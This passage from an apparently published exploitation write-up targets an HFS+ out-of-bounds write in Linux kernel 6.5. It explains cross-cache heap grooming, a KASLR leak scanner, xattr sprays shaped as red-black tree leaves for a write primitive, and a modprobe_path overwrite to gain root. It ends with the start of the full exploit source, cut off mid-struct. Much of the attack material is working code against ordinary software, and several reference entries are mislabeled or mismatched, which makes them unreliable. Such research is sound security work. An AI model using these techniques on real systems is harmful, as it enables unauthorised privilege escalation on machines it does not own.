+On the other hand, there is a classic Etenal writeup for CVE-2022-27666 that illustrates the idea and it has a much more practical approach – note that he had absolutely no choice but go down this path: <https://etenal.me/archives/1825>.
+
+Additionally, there is willsroot’s CTF problem and analysis for a cool little cross-cache trick that is not super transferable to real life: https://www.willsroot.io/2022/08/reviving-exploits-against-cred-struct.html, but very cool. And I’m sure there are a bunch of more, but the fact that Will said this in 2022:
+
+```
+ I found resources on this strategy quite scarce, and haven’t personally seen a CTF challenge that requires it.
+```
+
+Well, this reassures me that it makes a lot of sense to dig deeper here for pedagogical reasons.
+
+As with everything in computer science, the idea is generally simple. The point of the slab/slub allocator in the kernel is to do allocations practically optimally for objects which are smaller than a page, and as much as small object allocation happens so frequently in the kernel that the allocator had to be optimized multiple times to eventually arrive at the current SLUB architecture, it turns out that optimizing page allocation performance is just as crucial for memory allocation.
+
+Turns out, that problem had been already solved by the time Linux gained real traction.
+
+The original idea was invented by Harry Markowitz in the 60’s, and it was popularized in Donald Knuth’s The Art of Computer Programming that is referenced in [kernel docs](https://www.kernel.org/doc/gorman/html/understand/understand009.html). Similarly to other material you find in those volume of books, it remained a somewhat unsexy topic among kernel hackers to discuss page allocations until recently.
+
+So, to get a better grip on the concept, I attempted to write a simple simulator. The general idea is that, since this is not use-after-free:
+
+- We just have to allocate a bunch of objects, and at some point, the kmem_cache is going to allocate a slab from the page allocator (turns out to be an order-1 page block, which means it is 2*pagesize)
+- This is also true for kmalloc-1k and kmalloc-cg-1k.
+- The conclusion is that as I long as I can trigger the allocation of objects in both of these slab caches at roughly the same time, I might have a chance.
+
+How?
+
+- By running a bunch of simulated runs to convince me that whenever an order-2 or oder-3 page block split happens, there will be a healthy time window for kernel space code to grab two consecutive page allocations that are next to each other, like spatially next to each other
+
+I realized that at this point this becomes utterly speculative, so I coded up some python to see for myself.
+
+![](https://ssd-disclosure.com/wp-content/uploads/2025/03/image-20241018025829897-1024x654.png)
+
+Whenever there is a vertical red dotted line, we end up in a situation where two allocations randomly resulted in a scenario that is ideal for page level heap feng-shui: we could just overwrite our vulnerable slab, make the target slab grab the order-1 pages from the page allocator, and then we could just overflow into that memory region.
+
+Etenal (who seems to be a [great photographer](https://creation.etenal.me/) apart from being an elite kernel hacker, on an unrelated note) writes:
+
+```
+To mitigate this noise, I did something shown below:
+
+1. drain the freelist of order 0, 1, 2.
+2. allocate tons of order-2 objects(assume it’s N), by doing so, order 2 will borrow pages from order 3.
+3. free every half of objects from step 2, hold the other half. This creates N/2 more object back to order-2’s freelist.
+4. free all objects from step 1
+```
+
+This works like charm on a fairly idle QEMU system. Does it work in production? That depends on the memory allocation noise, but practically speaking it works well for OOB reads. The state of the buddy allocator free list is actually exposed via proc for each order:
+
+![](https://ssd-disclosure.com/wp-content/uploads/2025/03/image-20241019220316181-1-1024x129.png)
+
+One thing is for sure, since we are targeting kmalloc-1k which allocates slabs of length 8k bytes, corresponding to order-1 page allocations, it makes a lot of sense to trigger our OOB write on page-2 heap sprays.
+
+Why? Because, thanks to Donald Knuth, there is no question about one thing: just around the time when order-2 allocations were just split into to buddies in the buddy allocator, there is a high chance that we can grab two consecutive allocations for the memory regions backing our isolated `kmem_cache` slabs.
+
+Going back to our simulator and implementing the draining looks something like this:
+
+```
+ def simulate_time_evolution(self):
+        """Simulate kernel noise generation over a series of time steps."""
+        for time_step in range(TIME_STEPS):
+            self.generate_noise()
+        # Simulate freelist draining for cross-cache heap fengshui
+        if time_step == 80:
+            print("Draining freelists")
+            buddyinfo = self.buddy_allocator.get_free_list_state()
+            for _ in range(buddyinfo[0]):
+                 self.buddy_allocator.allocate(0)
+            for _ in range(buddyinfo[1]):
+                 self.buddy_allocator.allocate(1)
+            for _ in range(1):
+                 self.buddy_allocator.allocate(2)
+
+        # Record the current state of the buddy allocator's free lists
+        self.free_list_history.append(self.buddy_allocator.get_free_list_state())
+        # Check for consecutive order-1 block allocations
+        self.check_consecutive_allocations(time_step)
+```
+
+And this indeed results in a few spots ideal for cross-cache OOB **on each run** like this:
+
+![](https://ssd-disclosure.com/wp-content/uploads/2025/03/image-20241019221048734.png)
+
+To test the concept further, we wrote a little kernel module that exposes a `procfs` node as a sort of timing side-channel and it allows userspace to check whether these two consecutive slab allocations actually happened. Results?
+
+Guess what, when Etenal says:
+
+```
+Once it borrows pages from a higher order, two consecutively allocations will split the higher-order pages, and most importantly, the higher-order pages are a chunk of contiguous memory.
+```
+
+He is not wrong. Turns out that within 0.2 seconds from splitting order-2 page blocks, we are able to experimentally verify on a real kernel that this is the best time window to do a cross-cache attack that attempts to position two seperate `kmem_cache` slabs close to each other in memory (kmalloc-1k and kmalloc-cg-1k) so that our cross cache OOB becomes feasible.
+
+The nice part is that Mr. Knuth’s algorithm was optimized for performance which makes a lot of sense, but it is actually detrimental to the system that we can stay within 0.1 seconds within the intended time window on production kernels simply by collecting some stats on my own build that we instrumented with timing side channel facilities.
+
+##### Slabby memory forensics
+
+As simple as the following idea is, I’ve never seen it in exploits or CTF solutions. Since we can still not be completely sure about the cross-cache timing, we are going to rely on our ability to read up to 65k. Given that we are trying to cross-cache from kmalloc-1k to kmalloc-cg-1k slabs, this means that we have 8 complete slabs worth of slabs to miss, and we will still be able to read `tty_structs` sprayed all over kernel memory.
+
+Do we know exact offsets? No, we don’t, but we don’t actually have to.
+
+```
+/* Function to search for pointer triples and calculate KASLR base */
+void find_pointer_triples(uint8_t * buffer, int buffer_size, int * success, uint64_t * kaslr_base_out) {
+  for (int i = 0; i < buffer_size - 8; i++) {
+    /* Extract the first pointer */
+    uint64_t first_ptr = extract_pointer(buffer, i);
+
+    if (!is_valid_pointer(first_ptr))
+      /* Skip invalid pointers */
+      continue;
+
+    /* Extract the second pointer at the offset */
+    int second_ptr_pos = i + OFFSET_2ND_PTR;
+
+    if (second_ptr_pos + 8 > buffer_size)
+      continue;
+
+    uint64_t second_ptr = extract_pointer(buffer, second_ptr_pos);
+
+    if (!is_valid_pointer(second_ptr))
+      continue;
+
+    /* Extract the third pointer at the next offset */
+    int third_ptr_pos = second_ptr_pos + OFFSET_3RD_PTR - OFFSET_2ND_PTR;
+
+    if (third_ptr_pos + 8 > buffer_size)
+      continue;
+
+    uint64_t third_ptr = extract_pointer(buffer, third_ptr_pos);
+
+    if (!is_valid_pointer(third_ptr))
+      continue;
+
+    /* Calculate the differences */
+    int64_t diff_first = first_ptr - BASE_ADDR_FIRST;
+    int64_t diff_second = second_ptr - BASE_ADDR_SECOND;
+    int64_t diff_third = third_ptr - BASE_ADDR_THIRD;
+
+    printf("\n[+] Pointer triple found at byte offset %x:\n", i);
+    printf("\tFirst pointer:  0x%lx (Difference: 0x%lx)\n", first_ptr, diff_first);
+    printf("\tSecond pointer: 0x%lx (Difference: 0x%lx)\n", second_ptr, diff_second);
+    printf("\tThird pointer:  0x%lx (Difference: 0x%lx)\n", third_ptr, diff_third);
+
+    /* If all three differences match, calculate the KASLR base */
+    if (diff_first == diff_second && diff_first == diff_third) {
+      uint64_t kaslr_base = diff_first + KERNEL_BASE;
+
+      printf("\n[+] KASLR base: 0x%lx\n", kaslr_base);
+      * success = 1;
+      * kaslr_base_out = kaslr_base;
+
+      /* Stop once we find the KASLR base */
+      return;
+    }
+  }
+}
+```
+
+As simple as it looks like, the point of this code is just to search for kernel pointer looking values in the kernel leak dump. Given the structure of `tty_struct`, it becomes trivial to figure out the KASLR base with basic arithmetic. At this point, all that remains is to achieve some kind of stronger write primitive and escalate [modprobe_path](https://hu.wikipedia.org/wiki/Erd%C5%91s_P%C3%A1l), now that we know where we are in memory.
+
+It is super simple, but actually the inspiration for this came from an old script that my long-time hero, Imre Rad ([of GCP hacking fame](https://security.googleblog.com/2022/06/announcing-winners-of-2021-gcp-vrp-prize.html)) wrote back when we were coworkers in a penest lab. His Perl script was able to go through a physical memory dump obtained via JTAG from embeddded Linux devices and look for kernel data structures to recover complete process trees using similar offset-based heuristics with `task_structs` and related data, and it proved to be very useful on different occasions.
+
+##### Arbitrary write via red-black trees
+
+At this point we have all the basic blocks to actually start exploiting the vulnerability.
+
+We have a base address. Moreover, we are more than comfortable overwriting anything in `kmalloc-1k` or `kmalloc-cg-1k` with something like a 7/8 chance on first try.
+
+Given all the hardship we went through in `kmalloc-cg-1k`, it would be really nice to go for a simple in-cache overflow for the RIP control this time. As we discussed earlier, the objects to spray into arbitrary `kmem_cache`s are running out, but still in 6.5, we have the luxury to allocate `simple_xattrs`:
+
+``` cpp
+/**
+ * simple_xattr_alloc - allocate new xattr object
+ * @value: value of the xattr object
+ * @size: size of @value
+ *
+ * Allocate a new xattr object and initialize respective members. The caller is
+ * responsible for handling the name of the xattr.
+ *
+ * Return: On success a new xattr object is returned. On failure NULL is
+ * returned.
+ */
+struct simple_xattr * simple_xattr_alloc(const void * value, size_t size) {
+  struct simple_xattr * new_xattr;
+  size_t len;
+
+  /* wrap around? */
+  len = sizeof( * new_xattr) + size;
+  if (len < sizeof( * new_xattr))
+    return NULL;
+
+  new_xattr = kvmalloc(len, GFP_KERNEL);
+  if (!new_xattr)
+    return NULL;
+
+  new_xattr -> size = size;
+  memcpy(new_xattr -> value, value, size);
+  return new_xattr;
+}
+```
+
+Does this code makes any sense from a `cgroups` accounting perspective, given that unprivileged users could just randomly allocate a bunch of attributes on in-memory file systems, and write it down on the cost of `GFP_KERNEL`? No, it doesn’t, so it was changed to `GFP_KERNEL_ACCOUNT` in more recent kernel versions.
+
+Still, in Linux 6.5, we can still corrupt these objects via our primitive in `kmalloc-1k` trivially. How trivially? Well, it was shown by starlabs and some other folks that `tmpfs` inodes store extended attributes using `simple_xattr` structures and then it is only a matter of a small exercise to overwrite one of them to execute an unlink attack, given t[hat these are part of a linked list](https://starlabs.sg/blog/2022/06-io_uring-new-code-new-bugs-and-a-new-exploit-technique/) per-inode with zero hardening.
+
+This was changed in 6.2 because why not: <https://github.com/torvalds/linux/commit/3b4c7bc01727e3a465759236eeac03d0dd686da3>.
+
+Given that:
+
+```
+static inline void
+__rb_change_child(struct rb_node *old, struct rb_node *new,
+          struct rb_node *parent, struct rb_root *root)
+{
+    if (parent) {
+        if (parent->rb_left == old)
+            WRITE_ONCE(parent->rb_left, new);
+        else
+            WRITE_ONCE(parent->rb_right, new);
+    } else
+        WRITE_ONCE(root->rb_node, new);
+}
+```
+
+and the calling context, it is tempting to imagine a kind of red-black tree unlink attack similar to a linked list unlink attack. Practically speaking, we can always ensure using a bunch of attacker controlled nodes and extended attributes to achieve some kind of memory corruption.
+
+Still, the best course of action is to realize that on kmalloc-1k it is enough to spray 16 objects to saturate at least one `kmem_cache` slab. The way red-black trees are laid out in memory, the simple little idea that I’m actually pioneering in this writeup is the following.
+
+- Calculate how many `simple_xattrs` have to spray and into which kmalloc cache (For instance, in `kmalloc-1k`, 8 objects can fit on a single slab)
+- Make sure you can overwrite `simple_xattrs` comfortably using your OOB or UAF primitive
+
+Given that one allocates say, 16 `simple_xattrs` from userspace, that will result in 8 of them ending up in some unused slab, and another 8 in our cpu main-slab. So far that is accepted behavior, but given that we are able to allocate some vulnerable object in the same `kmem_cache,` we can overwrite one of the last 8 `kmalloc-1k` allocated objects. Now, this usually means that among a red-black tree of 15 nodes, one variable is forced to take on a random node.
+
+![](https://ssd-disclosure.com/wp-content/uploads/2025/03/image-20241019190014785.png)
+
+Well, we don’t know which, so we are running to risk of completely crashing the kernel after a few tries if we are not careful by corrupting the tree in various really bad ways.
+
+Now I’m sure that my favorite mathematician [Paul Erdos](https://hu.wikipedia.org/wiki/Erd%C5%91s_P%C3%A1l) would have loved to spend time on the general problem of figuring out all the interesting things that can happen if you are given a random red-black tree and a randomly selected node of it and you started to ask algorithmic questions about the resulting structures.
+
+Since we are completely stupid compared to that guy, what we are going to do instead is allocate a bunch of nodes in an order so that our last 8 allocations, that happen to be the interesting allocations that our write primitive can overwrite – so we allocate them in a way that they happen to be **8 red leaf nodes at the bottom** for our red black tree. How? Well, just basic python will tell you that this works:
+
+```
+void spray_xattr(void)
+{
+    char xattr_name[XATTR_NAME_MAX_SIZE];
+    char xattr_value[XATTR_NAME_MAX_SIZE];
+
+    int base_nodes[] = {7, 3, 11, 1, 5, 9, 13};
+    int leaf_nodes[] = {0, 2, 4, 6, 8, 10, 12, 14};
+    int base_size = sizeof(base_nodes) / sizeof(base_nodes[0]);
+    int leaf_size = sizeof(leaf_nodes) / sizeof(leaf_nodes[0]);
+
+    for (int i = 100; i < 111; i++) {
+        snprintf(xattr_value, XATTR_NAME_MAX_SIZE, "attilaszia-%d%512d", i, i);
+        snprintf(xattr_name, XATTR_NAME_MAX_SIZE, "security.%d", i);
+        setxattr("/tmp/tmpfs/xattr_node_3", xattr_name, xattr_value, strlen(xattr_value), 0);
+    }
+
+
+    for (int i = 0; i < base_size; i++) {
+        snprintf(xattr_value, XATTR_NAME_MAX_SIZE, "attilaszia-%d%512d", base_nodes[i], base_nodes[i]);
+        snprintf(xattr_name, XATTR_NAME_MAX_SIZE, "security.%02d", base_nodes[i]);
+        setxattr("/tmp/tmpfs/xattr_node", xattr_name, xattr_value, strlen(xattr_value), 0);
+    }
+
+    for (int i = 0; i < leaf_size; i++) {
+        snprintf(xattr_value, XATTR_NAME_MAX_SIZE, "attilaszia-%d%512d", leaf_nodes[i], leaf_nodes[i]);
+        snprintf(xattr_name, XATTR_NAME_MAX_SIZE, "security.%02d", leaf_nodes[i]);
+        setxattr("/tmp/tmpfs/xattr_node", xattr_name, xattr_value, strlen(xattr_value), 0);
+    }
+
+}
+```
+
+My data structures knowledge was pretty rusty when going into this, so if you are wondering why this works, here’s the gist of it.
+
+##### Red-Black Tree Properties Recap
+
+1.  Every node is either red or black.
+2.  The root is always black.
+3.  Red nodes cannot have red children (i.e., no two consecutive red nodes on any path).
+4.  Every path from a node to its descendant null nodes must have the same number of black nodes, called the black-height.
+
+Now, let’s break down what happens when you delete a **red leaf**:
+
+1.  **Leaf Removal Doesn’t Affect Black-Height:**
+    - A red leaf has no children, and removing it doesn’t affect the black nodes along any path to the null nodes. Therefore, the **black-height** of all paths remains the same, preserving that invariant.
+2.  **Red Node with No Red Parent:**
+    - By property 3, a red node cannot have a red parent, so deleting a red leaf doesn’t violate the rule about consecutive red nodes. The red parent (if it exists) is either black, or the red leaf was itself a root with no parent in which case this case doesn’t arise.
+
+The order of insertions looks somewhat random, and actually there are multiple choices there. Coding up some more python, we used a simple `Tk` canvas to visualize what happens inside the data structure in the kernel when we are allocating these extended attributes:
+
+![](https://ssd-disclosure.com/wp-content/uploads/2025/03/Screencastfrom2024-10-1920-15-41-ezgif.com-video-to-gif-converter.gif)
+
+This way, we are avoiding all the sketchy tree rotations during the erase calls, since those would definitely mess up our pointers and result in unhandled pagefaults and kernel crashes. Operations of this sort are problematic (`/lib/rbtree.c#L227`):
+
+```
+static __always_inline void
+____rb_erase_color(struct rb_node *parent, struct rb_root *root,
+    void (*augment_rotate)(struct rb_node *old, struct rb_node *new))
+{
+    struct rb_node *node = NULL, *sibling, *tmp1, *tmp2;
+
+while (true) {
+    /*
+     * Loop invariants:
+     * - node is black (or NULL on first iteration)
+     * - node is not the root (parent is not NULL)
+     * - All leaf paths going through parent and node have a
+     *   black node count that is 1 lower than other leaf paths.
+     */
+    sibling = parent->rb_right;
+    if (node != sibling) {  /* node == parent->rb_left */
+        if (rb_is_red(sibling)) {
+            /*
+             * Case 1 - left rotate at parent
+             *
+             *     P               S
+             *    / \             / \
+             *   N   s    -->    p   Sr
+             *      / \         / \
+             *     Sl  Sr      N   Sl
+             */
+            tmp1 = sibling->rb_left;
+            WRITE_ONCE(parent->rb_right, tmp1);
+            WRITE_ONCE(sibling->rb_left, parent);
+            rb_set_parent_color(tmp1, parent, RB_BLACK);
+            __rb_rotate_set_parents(parent, sibling, root,
+                        RB_RED);
+            augment_rotate(parent, sibling);
+            sibling = tmp1;
+        }
+```
+
+Once that is done, we have an almost arbitrary write.
+
+##### Escalation
+
+As we saw above, similarly to an unlink attack, we have something like `*ptr1->field = ptr2` and `*ptr2->field2 = ptr1`.
+
+As the [starlabs writeup](https://starlabs.sg/blog/2022/06-io_uring-new-code-new-bugs-and-a-new-exploit-technique/) points out:
+
+```
+Unfortunately, `next` is written to `prev` in line 2. This means that `prev` must be a valid pointer as well. This poses a significant restriction on the values that we can write to `next`. However, we can take advantage of the physmap to provide valid `prev` values.
+
+The physmap is a region of kernel virtual memory where physical memory pages are mapped contiguously. For example, if a machine has 4GiB (2^32 bytes) of memory, 32 bits (4 bytes) are required to address each byte of physical memory available in the system. Assuming the physmap starts at 0xffffffff00000000, any address from 0xffffffff00000000 to 0xffffffffffffffff will be valid as every value (from 0x00000000-0xffffffff) of the lower 4 bytes are required to address memory.
+```
+
+In our case, we are working with code in `include/linux/rbtree_augmented.h`:
+
+```
+static __always_inline struct rb_node *
+__rb_erase_augmented(struct rb_node *node, struct rb_root *root,
+             const struct rb_augment_callbacks *augment)
+{
+    struct rb_node *child = node->rb_right;
+    struct rb_node *tmp = node->rb_left;
+    struct rb_node *parent, *rebalance;
+    unsigned long pc;
+
+    if (!tmp) {
+        /*
+         * Case 1: node to erase has no more than 1 child (easy!)
+         *
+         * Note that if there is one child it must be red due to 5)
+         * and node must be black due to 4). We adjust colors locally
+         * so as to bypass __rb_erase_color() later on.
+         */
+        pc = node->__rb_parent_color;
+        parent = __rb_parent(pc);
+        __rb_change_child(node, child, parent, root);
+        if (child) {
+            child->__rb_parent_color = pc;
+            rebalance = NULL;
+        } else
+            rebalance = __rb_is_black(pc) ? parent : NULL;
+        tmp = parent;
+    } else if (!child) {
+        /* Still case 1, but this time the child is node->rb_left */
+        tmp->__rb_parent_color = pc = node->__rb_parent_color;
+        parent = __rb_parent(pc);
+        __rb_change_child(node, tmp, parent, root);
+        rebalance = NULL;
+        tmp = parent;
+```
+
+In `__rb_change_child` we overwrite the parent pointer with the child pointer as we discussed above. However, if the child pointer is not null, we also have to deal with `child->__rb_parent_color = pc;`. That is, we would like to perform the physmap trick by mapping our child pointer to a valid range (`0xfff888..`), and only introducing the ASCII characters on the lower bits of the address. There is one problem, though. When I tried this in gdb first, all of my write operations looked like that they are 4 of 8 bytes aligned.
+
+As most of us, security researchers, as much as I’m comfortable looking at assembly or decompiled Ghidra listings all day, I’m actually terrible at understanding C code as it is written with its fancy keywords and compiler directives, so first I suspected that this was the problem:
+
+```
+struct rb_node {
+    unsigned long  __rb_parent_color;
+    struct rb_node *rb_right;
+    struct rb_node *rb_left;
+} __attribute__((aligned(sizeof(long))));
+    /* The alignment might seem pointless, but allegedly CRIS needs it */
+```
+
+Although I exploited the issue with a ROP chain earlier, this was a scary moment because I really wanted to make this modprobe attack work. It was scary because an 8 bytes alignment could have prevented me from reusing the idea. Why? The reason is mundane. It is because the original value of the variable is `/sbin/modprobe` and we only control 4 bytes in our payload address. How can we overwrite this path to something attacker controllable like `/tmp/folder` if we can only write `tmp/` and some junk? Starlabs’ solution was to leave the leading slash in /sbin, and position the write off-bye-one to that. See where this is going? If we can only write at 8 bytes boundaries, we are in trouble. Luckily, the reason for the aligned writes was not due to `__attribute__((aligned(sizeof(long))))`, but something much more simple, this __rb_parent macro:
+
+```
+#define __rb_parent(pc)    ((struct rb_node *)(pc & ~3))
+
+#define __rb_color(pc)     ((pc) & 1)
+#define __rb_is_black(pc)  __rb_color(pc)
+#define __rb_is_red(pc)    (!__rb_color(pc))
+```
+
+This is called in the above code snippet. The idea is that the lower bits of the parent pointer store the color of the node, an the rest is used as the actual pointer. Luckily, it is only a 32 bits alignment. Therefore, we can execute the attack **in two steps**, first overwriting the path at the beginning by `/tmp` , then shifting the pointer by another 4 bytes, and writing `/bgp` or something else that we like. And this finally concludes the exploit. Once `modprobe` is redirected to a file of our control, exploitation becomes trivial:
+
+![](https://ssd-disclosure.com/wp-content/uploads/2025/03/image-20241018045242132.png)
+
+Quod erat demonstrandum.
+
+##### References
+
+1.  **Mac OS X Overview** – https://en.wikipedia.org/wiki/Mac_OS_X
+2.  **Introduction to Apple File System** – https://en.wikipedia.org/wiki/Apple_File_System
+3.  **macOS High Sierra Information** – https://en.wikipedia.org/wiki/MacOS_High_Sierra
+4.  **Apple’s HFS Plus File System Documentation** – https://developer.apple.com/library/archive/technotes/tn/tn1150.html
+5.  **Research on HFS Plus Structure** – https://dl.acm.org/doi/pdf/10.1145/3391202
+6.  **LWN Article Investigating Kernel Exploits** – https://lwn.net/Articles/652468/
+7.  **Kernel Exploit Write-up Follow-up** – https://lwn.net/Articles/652472/
+8.  **Linux Kernel Commit: kmalloc-cg-\* Introduction** – https://github.com/torvalds/linux/commit/494c1dfe855ec1f70f89552fce5eadf4a1717552
+9.  **Definition of GFP_KERNEL_ACCOUNT in Linux** – https://elixir.bootlin.com/linux/v6.5/C/ident/GFP_KERNEL_ACCOUNT
+10. **Exploring Linux’s Random kmalloc Caches** – https://sam4k.com/exploring-linux-random-kmalloc-caches/#introducing-random-kmalloc-caches
+11. **Linux Commit Attempting to Kill Caches** – https://github.com/torvalds/linux/commit/734bbc1c97ea7e46e0e53b087de16c87c03bd65f
+12. **Linux Security Summit Talk on Kernel Vulnerabilities** – https://www.youtube.com/watch?v=2hYzxsWeNcE&ab_channel=TheLinuxFoundation
+13. **KASLR (Kernel Address Space Layout Randomization)** – https://lwn.net/Articles/569635/
+14. **Privilege Escalation via execve Calls** – https://sam4k.com/like-techniques-modprobe_path/
+15. **Linux Source: fs/hfsplus/hfsplus_raw.h** – https://github.com/torvalds/linux/blob/master/fs/hfsplus/hfsplus_raw.h
+16. **Linux man-pages for setxattr System Call** – https://man7.org/linux/man-pages/man2/setxattr.2.html
+17. **Article on HFS Plus Known Issues** – https://etenal.me/archives/1825
+18. **Study on Slab Allocator Elasticity** – https://dl.acm.org/doi/10.1145/3372297.3423353
+19. **pahole Tool for Examining Structure Padding** – https://linux.die.net/man/1/pahole
+20. **Chuck Norris Joke API** – https://api.chucknorris.io/jokes/etd9c1v9smqxo2xonfm2lq
+21. **Kernel Exploit: `tty_struct` Documentation** – https://github.com/smallkirby/kernelpwn/blob/master/structs.md#tty_struct
+22. **Kernel Exploit: `tty_file_private` Documentation** – https://github.com/smallkirby/kernelpwn/blob/master/structs.md#tty_file_private
+23. **Kernel Exploit: `poll_list, pollfd` Documentation** – https://github.com/smallkirby/kernelpwn/blob/master/structs.md#poll_list
+24. **Kernel Exploit: `user_key_payload` Documentation** – https://github.com/smallkirby/kernelpwn/blob/master/structs.md#user_key_payload
+25. **Kernel Exploit: `setxattr` Documentation** – https://github.com/smallkirby/kernelpwn/blob/master/structs.md#\_setxattr
+26. **Kernel Exploit: `seq_operations` Documentation** – https://github.com/smallkirby/kernelpwn/blob/master/structs.md#seq_operations
+27. **Kernel Exploit: `subprocess_info` Documentation** – https://github.com/smallkirby/kernelpwn/blob/master/structs.md#subprocess_info
+28. **Discussion of Killed Kernel Objects** – https://lwn.net/Articles/944647/
+29. **SLUB Allocator Security Paper** – https://www.usenix.org/system/files/usenixsecurity24-maar-slubstick.pdf
+30. **Understanding the Linux Kernel Memory Allocator** – https://www.kernel.org/doc/gorman/html/understand/understand009.html
+31. **Personal Website of Photographer** – https://creation.etenal.me/
+32. **modprobe_path Overview** – [https://hu.wikipedia.org/wiki/Erd%C5%91s_P%C3%A1l](https://hu.wikipedia.org/wiki/Erdős_Pál)
+33. **Winners of the 2021 GCP VRP Prize** – https://security.googleblog.com/2022/06/announcing-winners-of-2021-gcp-vrp-prize.html
+34. **Linked List Behavior in Kernel Structures** – https://starlabs.sg/blog/2022/06-io_uring-new-code-new-bugs-and-a-new-exploit-technique/
+35. **Biography of Mathematician Paul Erdos** – [https://hu.wikipedia.org/wiki/Erd%C5%91s_P%C3%A1l](https://hu.wikipedia.org/wiki/Erdős_Pál)
+36. **starlabs: Exploiting io_uring Bugs** – https://starlabs.sg/blog/2022/06-io_uring-new-code-new-bugs-and-a-new-exploit-technique/
+
+##### Exploit
+
+```
+/*
+ * exploit.c
+ *
+ * Attila Szasz <szasza.contact@gmail.com>
+ * @4ttil4sz1a
+ *
+ * Exploit for hfs+ slab out of bounds write
+ * targeting Linux kernel 6.5
+ *
+ */
+
+#define _GNU_SOURCE
+
+#include <fcntl.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <limits.h>
+#include <stdint.h>
+#include <unistd.h>
+#include <sched.h>
+#include <pthread.h>
+#include <sys/ioctl.h>
+#include <sys/types.h>
+#include <sys/socket.h>
+#include <sys/xattr.h>
+#include <sys/syscall.h>
+#include <sys/wait.h>
+#include <sys/shm.h>
+#include <linux/keyctl.h>
+#include <stdint.h>
+#include <stdbool.h>
+#include <time.h>
+#include <zlib.h>
+#include <endian.h>
+#include <stdint.h>
+#include <linux/types.h>
+#include <errno.h>
+#include <sys/mount.h>
+#include <pwd.h>
+#include <grp.h>
+#include <semaphore.h>
+
+
+#define KEY_DESC_MAX_SIZE 900
+#define XATTR_NAME_MAX_SIZE 1024
+#define MODPROBE_PATH "/proc/sys/kernel/modprobe"
+#define BUFFER_SIZE 256
+
+/*
+#define DEBUG_CROSSCACHE 1
+*/
+
+/* see security/keys/key.c */
+#define SPRAY_KEY_SIZE 13
+#define SPRAY_KEY_SIZE_INIT 6
+#define SPRAY_TTY_INITIAL 6
+#define SPRAY_TTY_SIZE 9
+#define SPRAY_XATTR_SIZE_MODPROBE 15
+
+#define do_error_exit(msg) do {perror("[-] " msg); exit(EXIT_FAILURE); } while (0)
+
+#define KERNEL_BASE_LOWER 0xffffffff80000000
+#define KERNEL_BASE_UPPER 0xffffffffc0000000
+
+#define OFFSET_2ND_PTR 0x230
+#define OFFSET_3RD_PTR (OFFSET_2ND_PTR + (0x60))
+
+#define BASE_ADDR_FIRST  0xffffffff82284be0
+#define BASE_ADDR_SECOND 0xffffffff81631bc0
+#define BASE_ADDR_THIRD  0xffffffff81633e30
+
+#define MODPROBE_ADDR_ONE 0xffffffff82b3f638
+#define MODPROBE_ADDR_TWO 0xffffffff82b3f63c
+
+#define KERNEL_BASE 0xffffffff81000000
+
+#define PIPE_SPRAY_NUM 20
+
+#define PGV_1PAGE_SPRAY_NUM 0x100
+
+#define PGV_4PAGES_START_IDX PGV_1PAGE_SPRAY_NUM
+#define PGV_4PAGES_SPRAY_NUM 0x100
+
+#define PGV_8PAGES_START_IDX (PGV_4PAGES_START_IDX + PGV_4PAGES_SPRAY_NUM)
+#define PGV_8PAGES_SPRAY_NUM 0x100
+
+int pgv_1page_start_idx;
+int pgv_4pages_start_idx = PGV_4PAGES_START_IDX;
+int pgv_8pages_start_idx = PGV_8PAGES_START_IDX;
+
+uint64_t kaslr_base_recovered;
+
+#define PGV_PAGE_NUM 1000
+#define PACKET_VERSION 10
+#define PACKET_TX_RING 13
+
+struct tpacket_req {
+    unsigned int tp_block_size;
+    unsigned int tp_block_nr;
+    unsigned int tp_frame_size;
+    unsigned int tp_frame_nr;
+};
+
+/* Each allocation is (size * nr) bytes, aligned to PAGE_SIZE */
+struct pgv_page_request {
+    int idx;
+    int cmd;
+    unsigned int size;
+    unsigned int nr;
+};
+
+/* Operations type */
+enum {
+    CMD_ALLOC_PAGE,
+    CMD_FREE_PAGE,
+    CMD_EXIT,
+};
+
+/* Tpacket version for setsockopt */
+enum tpacket_versions {
+    TPACKET_V1,
+    TPACKET_V2,
+    TPACKET_V3,
+};
+
+typedef int32_t key_serial_t;
+
+#define CHUNK 16384
+
+#define __packed __attribute__((packed))
+
+#define HFSPLUS_ATTR_MAX_STRLEN 127
+
+typedef __be32 hfsplus_cnid;
+typedef __be16 hfsplus_unichr;
+typedef __u32 u32;
+typedef __u16 u16;
+typedef __u8 u8;
+typedef __s8 s8;
+
+struct write4_payload {
+    void *next;
+    void *prev;
+    uint8_t name_offset;
+} __attribute__((packed));
+
+uint64_t get_keyring_leak(key_serial_t *id_buffer, uint32_t id_buffer_size);
+
+void release_keys(key_serial_t *id_buffer, uint32_t id_buffer_size);
+
+static inline key_serial_t add_key(const char *type, const char *description, const void *payload, size_t plen, key_serial_t ringid)
+{
+    return syscall(__NR_add_key, type, description, payload, plen, ringid);
+}
+
+static inline long keyctl(int operation, unsigned long arg2, unsigned long arg3, unsigned long arg4, unsigned long arg5)
+{
+    return syscall(__NR_keyctl, operation, arg2, arg3, arg4, arg5);
+}
+
+void set_cpu_affinity(int cpu_n, pid_t pid);
+
+void spray_tty_struct(int num);
+
+key_serial_t *spray_keyring(uint32_t spray_size, uint32_t offset);
+
+
+struct hfsplus_attr_unistr {
+    __be16 length;
+    hfsplus_unichr unicode[HFSPLUS_ATTR_MAX_STRLEN];
+} __packed;
+
+/* HFS+ attributes tree key */
+struct hfsplus_attr_key {
+    __be16 key_len;
+    __be16 pad;
+    hfsplus_cnid cnid;
+    __be32 start_block;
+    struct hfsplus_attr_unistr key_name;
+} __packed;
+
+#define HFSPLUS_ATTR_KEYLEN    sizeof(struct hfsplus_attr_key)
+
+/* A single contiguous area of a file */
+struct hfsplus_extent {
+    __be32 start_block;
+    __be32 block_count;
+} __packed;
+typedef struct hfsplus_extent hfsplus_extent_rec[8];
+
+/* Information for a "Fork" in a file */
+struct hfsplus_fork_raw {
+    __be64 total_size;
+    __be32 clump_size;
+    __be32 total_blocks;
+    hfsplus_extent_rec extents;
+} __packed;
+
+/* HFS+ Volume Header */
+struct hfsplus_vh {
+    __be16 signature;
+    __be16 version;
+    __be32 attributes;
+    __be32 last_mount_vers;
+    u32 reserved;
+
+    __be32 create_date;
+    __be32 modify_date;
+    __be32 backup_date;
+    __be32 checked_date;
+
+    __be32 file_count;
+    __be32 folder_count;
+
+    __be32 blocksize;
+    __be32 total_blocks;
+    __be32 free_blocks;
+
+    __be32 next_alloc;
+    __be32 rsrc_clump_sz;
